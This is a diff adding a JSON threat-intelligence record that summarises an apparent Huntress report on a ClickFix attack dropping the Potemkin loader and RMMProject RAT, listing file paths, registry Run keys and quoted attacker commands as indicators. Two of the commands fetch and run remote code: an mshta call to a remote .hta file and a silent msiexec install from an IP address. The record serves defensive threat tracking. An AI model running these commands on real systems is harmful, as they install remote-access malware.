@@ -1,0 +1,71 @@
+{
+ "id": "2026-06-16-huntress-potemkin-loader-rmmproject-the-anatomy-of-a-clickfix-attack",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Potemkin Loader & RMMProject The Anatomy of a ClickFix Attack",
+ "url": "https://www.huntress.com/blog/potemkin-loader-rmmproject-clickfix-attack",
+ "published": "2026-06-16",
+ "summary": "A ClickFix infection drops Potemkin loader and RMMProject RAT, leading to browser theft, hidden remote desktop, and lateral movement across over 11 hosts.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "pcalua.exe -a mshta.exe -c https://cl.distritovagas.com/hte.hta \\1",
+   "program": "pcalua.exe",
+   "section": "What happened?"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\RunSearch",
+   "section": "Potemkin loader"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Users\\username\\AppData\\Local\\Temp\\cloudflared\\svchost.exe",
+   "section": "Cloudflare tunnel (Patient 0)"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\Temp\\D0OK1nWwId9W.ps1",
+   "section": "The part where a human shows up"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "msiexec.exe /i http://77.110.122.58:23205/cons_1.0.1.msi /quiet /norestart /l*v C:\\ProgramData\\p\\msi.log /sc",
+   "program": "msiexec.exe",
+   "section": "The part where a human shows up"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\p\\yH88LG8yCOnU.ps1",
+   "section": "The part where a human shows up"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\EdgeUpdate",
+   "section": "The part where a human shows up"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /Q /c C:\\Windows\\TEMP\\IHYLqc.bat & C:\\Windows\\system32\\cmd.exe /Q /c",
+   "program": "cmd.exe",
+   "section": "The part where a human shows up"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\config\\systemprofile\\AppData\\Local\\FdgW2ni2h0it\\sq8whb\\node.exe",
+   "section": "The part where a human shows up"
+  }
+ ]
+}
